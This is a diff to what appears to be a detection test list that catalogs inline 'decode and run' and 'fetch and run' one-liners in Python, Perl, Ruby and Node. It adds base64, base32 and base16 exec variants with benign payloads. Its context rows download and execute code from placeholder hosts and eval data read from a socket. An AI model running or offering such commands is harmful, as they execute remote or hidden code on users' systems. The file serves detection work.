@@ -22,6 +22,12 @@ python|bytes.fromhex|inline-decode-run|python3 -c "exec(bytes.fromhex('7072696e7
 python|unhexlify|inline-decode-run|python3 -c "exec(binascii.unhexlify('7072696e74283129'))"
 python|zlib.decompress|inline-decode-run|python3 -c "exec(zlib.decompress(open('x','rb').read()))"
 python|codecs.decode|inline-decode-run|python3 -c "exec(codecs.decode('cevag(1)','rot13'))"
+python|urlsafe_b64decode|inline-decode-run|python3 -c "exec(base64.urlsafe_b64decode('cHJpbnQoMSk='))"
+python|standard_b64decode|inline-decode-run|python3 -c "exec(base64.standard_b64decode('cHJpbnQoMSk='))"
+python|b32decode|inline-decode-run|python3 -c "exec(base64.b32decode('OBZGS3TUFAYSS==='))"
+python|b16decode|inline-decode-run|python3 -c "exec(base64.b16decode('7072696E74283129'))"
+python|b85decode|inline-decode-run|python3 -c "exec(base64.b85decode('x'))"
+python|a85decode|inline-decode-run|python3 -c "exec(base64.a85decode('x'))"
 perl|system|inline-fetch-run|perl -e 'system(LWP::Simple::get("https://get.invalid/x"))'
 perl|system|inline-fetch-run|perl -e 'system LWP::Simple::get("https://get.invalid/x")'
 perl|exec|inline-fetch-run|perl -e 'exec(LWP::Simple::get("https://get.invalid/x"))'
@@ -47,6 +53,8 @@ ruby|Net::HTTP|inline-fetch-run|ruby -e 'eval(Net::HTTP.get(URI("https://get.inv
 ruby|URI.open|inline-fetch-run|ruby -e 'eval(URI.open("https://get.invalid/x").read)'
 ruby|TCPSocket|inline-fetch-run|ruby -e 'eval(TCPSocket.new("192.0.2.1",4444).read)'
 ruby|decode64|inline-decode-run|ruby -e 'eval(Base64.decode64("cHV0cyAx"))'
+ruby|strict_decode64|inline-decode-run|ruby -e 'eval(Base64.strict_decode64("cHV0cyAx"))'
+ruby|urlsafe_decode64|inline-decode-run|ruby -e 'eval(Base64.urlsafe_decode64("cHV0cyAx"))'
 node|execSync|inline-fetch-run|node -e "fetch('https://get.invalid/x').then(r=>r.text()).then(t=>execSync(t))"
 node|spawnSync|inline-fetch-run|node -e "fetch('https://get.invalid/x').then(r=>r.text()).then(t=>spawnSync(t))"
 node|child_process|inline-fetch-run|node -e "const c=require('child_process');fetch('https://get.invalid/x').then(r=>r.text()).then(t=>c.spawn(t))"
